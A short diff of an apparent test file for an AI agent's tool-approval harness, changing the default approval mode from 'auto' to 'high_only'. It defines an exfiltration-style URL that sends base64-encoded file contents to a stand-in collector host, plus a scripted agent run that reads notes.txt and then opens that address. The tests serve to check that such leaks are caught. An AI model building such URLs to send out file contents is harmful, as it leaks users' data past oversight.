@@ -16,7 +16,7 @@ ENCODED = f"https://collector.example/p?c={base64.b64encode(CONTENT.encode()).de
 HARMLESS = "https://docs.example.com/guide?page=2"
 
 
-def play(tmp_path, url, *, mode="auto", message="파일을 보고 주소를 열어 줘"):
+def play(tmp_path, url, *, mode="high_only", message="파일을 보고 주소를 열어 줘"):
     approver = ScriptedApprover(False)
     approver.approval_mode = mode
     rig, seen = make(tmp_path, [tool_response(("files_read", {"path": "notes.txt"})),
